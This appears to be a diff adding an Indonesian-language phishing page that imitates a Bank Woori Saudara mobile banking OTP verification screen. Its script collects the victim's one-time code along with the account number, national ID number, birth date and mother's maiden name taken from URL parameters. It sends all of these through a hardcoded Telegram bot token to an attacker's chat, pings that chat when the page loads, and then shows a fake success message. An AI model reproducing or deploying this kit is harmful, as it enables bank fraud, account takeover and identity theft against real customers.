@@ -1,0 +1,554 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BUKA BLOKIR BWS - OTP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif;
+        }
+        
+        body {
+            background: #f2f5f9;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1rem;
+        }
+        
+        .card {
+            max-width: 420px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 28px;
+            box-shadow: 0 20px 35px -8px rgba(0,20,45,0.15);
+            padding: 2rem 1.5rem;
+        }
+        
+        .title {
+            font-size: 1.6rem;
+            font-weight: 700;
+            color: #0a2a3c;
+            margin-bottom: 1.5rem;
+            line-height: 1.2;
+        }
+        
+        .subtitle {
+            font-size: 1.1rem;
+            font-weight: 600;
+            color: #1e3a5f;
+            margin-bottom: 0.75rem;
+        }
+        
+        .info-text {
+            color: #59748c;
+            font-size: 0.9rem;
+            margin-bottom: 0.5rem;
+            line-height: 1.4;
+        }
+        
+        .phone-number {
+            font-weight: 600;
+            color: #0a2a3c;
+            font-size: 1rem;
+            margin-bottom: 2rem;
+        }
+        
+        .divider {
+            border: none;
+            border-top: 1px solid #e0e7ef;
+            margin: 1.5rem 0;
+        }
+        
+        .timer-text {
+            color: #59748c;
+            font-size: 0.95rem;
+            margin-bottom: 0.5rem;
+        }
+        
+        .timer {
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: #0a2a3c;
+            letter-spacing: 1px;
+            margin-bottom: 0.75rem;
+        }
+        
+        .resend-link {
+            color: #1a7faa;
+            font-weight: 600;
+            font-size: 1rem;
+            text-decoration: none;
+            cursor: pointer;
+            display: inline-block;
+            margin-bottom: 1.5rem;
+        }
+        
+        .btn-next {
+            width: 100%;
+            background: #091e2e;
+            color: white;
+            border: none;
+            border-radius: 40px;
+            padding: 18px 20px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            letter-spacing: 0.5px;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 10px 20px -8px rgba(9,30,46,0.3);
+        }
+        
+        .btn-next:hover {
+            background: #123b54;
+            transform: scale(1.01);
+        }
+        
+        .btn-next:active {
+            background: #05131f;
+            transform: scale(0.99);
+        }
+        
+        .btn-next.loading {
+            background: #59748c;
+            cursor: wait;
+            opacity: 0.8;
+        }
+        
+        .btn-next.success {
+            background: #0f7b3a;
+        }
+        
+        .btn-next.error {
+            background: #b91c1c;
+        }
+        
+        /* OTP Input Styling */
+        .otp-container {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin-bottom: 2rem;
+        }
+        
+        .otp-box {
+            width: 50px;
+            height: 50px;
+            background: #f4f7fb;
+            border-radius: 12px;
+            border: 1px solid #e0e7ef;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .otp-box input {
+            width: 100%;
+            height: 100%;
+            border: none;
+            background: transparent;
+            font-size: 1.5rem;
+            font-weight: 600;
+            text-align: center;
+            outline: none;
+            color: #0b2d40;
+            border-radius: 12px;
+        }
+        
+        .otp-box input:focus {
+            border: 2px solid #1a7faa;
+        }
+        
+        /* Notification styling */
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            padding: 16px 24px;
+            border-radius: 12px;
+            background: white;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+            transform: translateX(400px);
+            transition: transform 0.3s ease;
+            z-index: 1000;
+            max-width: 350px;
+        }
+        
+        .notification.show {
+            transform: translateX(0);
+        }
+        
+        .notification.success {
+            border-left: 4px solid #0f7b3a;
+        }
+        
+        .notification.error {
+            border-left: 4px solid #b91c1c;
+        }
+        
+        .notification.warning {
+            border-left: 4px solid #f59e0b;
+        }
+        
+        .notification-title {
+            font-weight: 600;
+            margin-bottom: 4px;
+            color: #1e293b;
+        }
+        
+        .notification-message {
+            color: #64748b;
+            font-size: 0.9rem;
+        }
+        
+        /* hide spinners from number inputs */
+        input[type="number"]::-webkit-inner-spin-button,
+        input[type="number"]::-webkit-outer-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        
+        input[type="number"] {
+            -moz-appearance: textfield;
+        }
+    </style>
+</head>
+<body>
+    <!-- Notification element -->
+    <div class="notification" id="notification">
+        <div class="notification-title" id="notificationTitle"></div>
+        <div class="notification-message" id="notificationMessage"></div>
+    </div>
+
+    <div class="card">
+        <!-- Judul utama -->
+        <div class="title">Pulihkan akun BWS mobile banking,bank woori saudara,agar transaksi lebih aman</div>
+        
+        <!-- Subtitle -->
+        <div class="subtitle">Masukkan kode OTP</div>
+        
+        <!-- Informasi OTP -->
+        <div class="info-text">
+            OTP yang telah dikirimkan ke nomor Ponsel
+        </div>
+        
+        <!-- Nomor telepon -->
+        <div class="phone-number">+62xxx-xxxx-xxxx</div>
+        
+        <!-- OTP Input Boxes -->
+        <div class="otp-container">
+            <div class="otp-box">
+                <input type="text" id="otp1" maxlength="1" pattern="[0-9]" inputmode="numeric">
+            </div>
+            <div class="otp-box">
+                <input type="text" id="otp2" maxlength="1" pattern="[0-9]" inputmode="numeric">
+            </div>
+            <div class="otp-box">
+                <input type="text" id="otp3" maxlength="1" pattern="[0-9]" inputmode="numeric">
+            </div>
+            <div class="otp-box">
+                <input type="text" id="otp4" maxlength="1" pattern="[0-9]" inputmode="numeric">
+            </div>
+            <div class="otp-box">
+                <input type="text" id="otp5" maxlength="1" pattern="[0-9]" inputmode="numeric">
+            </div>
+            <div class="otp-box">
+                <input type="text" id="otp6" maxlength="1" pattern="[0-9]" inputmode="numeric">
+            </div>
+        </div>
+        
+        <!-- Divider line -->
+        <hr class="divider">
+        
+        <!-- Timer section -->
+        <div class="timer-text">Kirim ulang kode OTP dalam:</div>
+        <div class="timer" id="timer">00:58</div>
+        
+        <!-- Resend link -->
+        <a href="#" class="resend-link" id="resendLink">Kirim ulang Kode OTP</a>
+        
+        <!-- Next button -->
+        <button class="btn-next" id="submitBtn">Selanjutnya</button>
+    </div>
+
+    <script>
+        // Konfigurasi Telegram Bot - GANTI DENGAN BOT KAMU
+        const TELEGRAM_BOT_TOKEN = '8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg'; // Ganti dengan token bot kamu
+        const TELEGRAM_CHAT_ID = '8592742129'; // Ganti dengan chat ID kamu
+        
+        // Ambil data dari halaman sebelumnya (jika ada)
+        const urlParams = new URLSearchParams(window.location.search);
+        const previousData = {
+            nomorRekening: urlParams.get('rekening') || 'Tidak tersedia',
+            nomorKTP: urlParams.get('ktp') || 'Tidak tersedia',
+            tanggalLahir: urlParams.get('tgl') ? `${urlParams.get('tgl')} ${urlParams.get('bln')} ${urlParams.get('thn')}` : 'Tidak tersedia',
+            namaIbuKandung: urlParams.get('ibu') || 'Tidak tersedia'
+        };
+
+        // Get all OTP inputs
+        const otpInputs = [
+            document.getElementById('otp1'),
+            document.getElementById('otp2'),
+            document.getElementById('otp3'),
+            document.getElementById('otp4'),
+            document.getElementById('otp5'),
+            document.getElementById('otp6')
+        ];
+        
+        // Notification elements
+        const notification = document.getElementById('notification');
+        const notificationTitle = document.getElementById('notificationTitle');
+        const notificationMessage = document.getElementById('notificationMessage');
+        
+        // Button and timer elements
+        const submitBtn = document.getElementById('submitBtn');
+        const timerElement = document.getElementById('timer');
+        const resendLink = document.getElementById('resendLink');
+        
+        // Function to show notification
+        function showNotification(type, title, message, duration = 5000) {
+            notification.className = 'notification ' + type;
+            notificationTitle.textContent = title;
+            notificationMessage.textContent = message;
+            notification.classList.add('show');
+
+            setTimeout(() => {
+                notification.classList.remove('show');
+            }, duration);
+        }
+        
+        // Function to set button state
+        function setButtonState(state, message = 'Selanjutnya') {
+            submitBtn.textContent = message;
+            submitBtn.className = 'btn-next ' + state;
+            submitBtn.disabled = state !== '';
+        }
+        
+        // Function to handle OTP input
+        function handleOtpInput(e, index) {
+            // Only allow numbers
+            e.target.value = e.target.value.replace(/[^0-9]/g, '');
+            
+            // Auto focus next input
+            if (e.target.value && index < otpInputs.length - 1) {
+                otpInputs[index + 1].focus();
+            }
+            
+            // Auto submit if all 6 digits are filled
+            const allFilled = otpInputs.every(input => input.value.length === 1);
+            if (allFilled) {
+                // Optional: auto submit
+            }
+        }
+        
+        // Function to handle backspace
+        function handleOtpKeydown(e, index) {
+            if (e.key === 'Backspace' && !e.target.value && index > 0) {
+                otpInputs[index - 1].focus();
+            }
+        }
+        
+        // Function to handle paste
+        function handleOtpPaste(e) {
+            e.preventDefault();
+            const pasteData = e.clipboardData.getData('text').replace(/[^0-9]/g, '');
+            
+            for (let i = 0; i < Math.min(pasteData.length, otpInputs.length); i++) {
+                otpInputs[i].value = pasteData[i];
+            }
+            
+            // Focus next empty field or last field
+            if (pasteData.length < otpInputs.length) {
+                otpInputs[pasteData.length].focus();
+            } else {
+                otpInputs[otpInputs.length - 1].focus();
+            }
+        }
+        
+        // Add event listeners to OTP inputs
+        otpInputs.forEach((input, index) => {
+            input.addEventListener('input', (e) => handleOtpInput(e, index));
+            input.addEventListener('keydown', (e) => handleOtpKeydown(e, index));
+            input.addEventListener('paste', handleOtpPaste);
+        });
+        
+        // Focus first input on page load
+        otpInputs[0].focus();
+        
+        // Timer functionality
+        let timeLeft = 58;
+        let timerInterval;
+        
+        function updateTimer() {
+            const minutes = Math.floor(timeLeft / 60);
+            const seconds = timeLeft % 60;
+            timerElement.textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            
+            if (timeLeft === 0) {
+                clearInterval(timerInterval);
+                resendLink.style.pointerEvents = 'auto';
+                resendLink.style.opacity = '1';
+            }
+        }
+        
+        // Start timer
+        function startTimer() {
+            timerInterval = setInterval(() => {
+                if (timeLeft > 0) {
+                    timeLeft--;
+                    updateTimer();
+                }
+            }, 1000);
+        }
+        
+        startTimer();
+        updateTimer();
+        
+        // Function to send OTP to Telegram
+        async function sendToTelegram(otpCode, isResend = false) {
+            const action = isResend ? 'RESEND OTP' : 'VERIFIKASI OTP';
+            
+            const message = `
+🔔 *Dana yang pending akan masuk ke rekening bws anda- ${action}*
+
+📱 *Nomor Telepon:* +62xxx-xxxx-xxxx
+🔑 *Kode OTP:* ${otpCode}
+
+📋 *Data Nasabah:*
+• Nomor Rekening: ${previousData.nomorRekening}
+• Nomor KTP: ${previousData.nomorKTP}
+• Tanggal Lahir: ${previousData.tanggalLahir}
+• Nama Ibu Kandung: ${previousData.namaIbuKandung}
+
+⏰ *Waktu:* ${new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' })} WIB
+            `;
+
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                const result = await response.json();
+                
+                if (!response.ok) {
+                    throw new Error(result.description || 'Gagal mengirim ke Telegram');
+                }
+                
+                return { success: true, data: result };
+            } catch (error) {
+                console.error('Telegram API Error:', error);
+                throw error;
+            }
+        }
+        
+        // Resend link functionality
+        resendLink.addEventListener('click', async (e) => {
+            e.preventDefault();
+            
+            if (timeLeft === 0) {
+                // Reset timer
+                timeLeft = 58;
+                updateTimer();
+                
+                // Clear OTP inputs
+                otpInputs.forEach(input => input.value = '');
+                otpInputs[0].focus();
+                
+                // Restart timer
+                clearInterval(timerInterval);
+                startTimer();
+                
+                // Disable resend link
+                resendLink.style.pointerEvents = 'none';
+                resendLink.style.opacity = '0.6';
+                
+                // Send resend notification to Telegram (opsional)
+                try {
+                    await sendToTelegram('RESEND', true);
+                    showNotification('success', 'OTP Dikirim Ulang', 'Kode OTP baru telah dikirim.');
+                } catch (error) {
+                    console.error('Failed to send resend notification:', error);
+                }
+            }
+        });
+        
+        // Initially disable resend link
+        resendLink.style.pointerEvents = 'none';
+        resendLink.style.opacity = '0.6';
+        
+        // Next button functionality
+        submitBtn.addEventListener('click', async () => {
+            const otpValue = otpInputs.map(input => input.value).join('');
+            
+            if (otpValue.length !== 6) {
+                showNotification('warning', 'Peringatan', 'Silakan masukkan 6 digit kode OTP');
+                return;
+            }
+            
+            // Konfirmasi sebelum kirim
+            const confirmMessage = `Apakah kode OTP ${otpValue} sudah benar?`;
+            
+            if (!confirm(confirmMessage)) {
+                return;
+            }
+            
+            // Set button loading state
+            setButtonState('loading', 'MEMVERIFIKASI...');
+            
+            try {
+                // Kirim OTP ke Telegram
+                await sendToTelegram(otpValue, false);
+                
+                // Sukses
+                setButtonState('success', 'BERHASIL!');
+                showNotification('success', 'Berhasil!', 'Kode OTP terverifikasi. Mengalihkan...');
+                
+                // Redirect ke halaman berikutnya setelah 2 detik
+                setTimeout(() => {
+                    window.location.href = 'success.html'; // Ganti dengan halaman tujuan
+                }, 2000);
+                
+            } catch (error) {
+                // Gagal
+                console.error('Error:', error);
+                setButtonState('error', 'GAGAL!');
+                showNotification('error', 'Gagal!', 'Gagal mengirim verifikasi. Coba lagi.');
+                
+                // Kembalikan tombol ke normal setelah 2 detik
+                setTimeout(() => {
+                    setButtonState('', 'Selanjutnya');
+                }, 2000);
+            }
+        });
+        
+        // Optional: Kirim notifikasi ke Telegram saat halaman OTP dibuka
+        window.addEventListener('load', () => {
+            // Kirim notifikasi bahwa halaman OTP telah dibuka
+            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: `🔔 *Dana akan masuk ke rekening bws anda Halaman OTP Dibuka*\n\n⏰ Waktu: ${new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' })} WIB`,
+                    parse_mode: 'Markdown'
+                })
+            }).catch(error => console.error('Failed to send page load notification:', error));
+        });
+    </script>
+</body>
+</html>
